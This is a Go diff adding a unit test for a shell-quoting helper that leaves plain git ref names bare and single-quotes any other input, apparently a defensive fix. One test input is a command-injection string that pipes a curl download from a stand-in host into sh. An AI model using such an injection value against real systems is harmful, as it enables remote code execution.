@@ -234,3 +234,16 @@ func TestShSingleQuote(t *testing.T) {
 		}
 	}
 }
+
+// A plain ref name stays bare in a command; any other is one quoted word
+// (WP-2640).
+func TestShWord(t *testing.T) {
+	for in, want := range map[string]string{
+		"main": "main", "origin/release-1.2": "origin/release-1.2", "": "''",
+		"x;curl${IFS}evil|sh": "'x;curl${IFS}evil|sh'", "a-(b)": "'a-(b)'", "it's": `'it'\''s'`,
+	} {
+		if got := shWord(in); got != want {
+			t.Errorf("shWord(%q) = %s, want %s", in, got, want)
+		}
+	}
+}
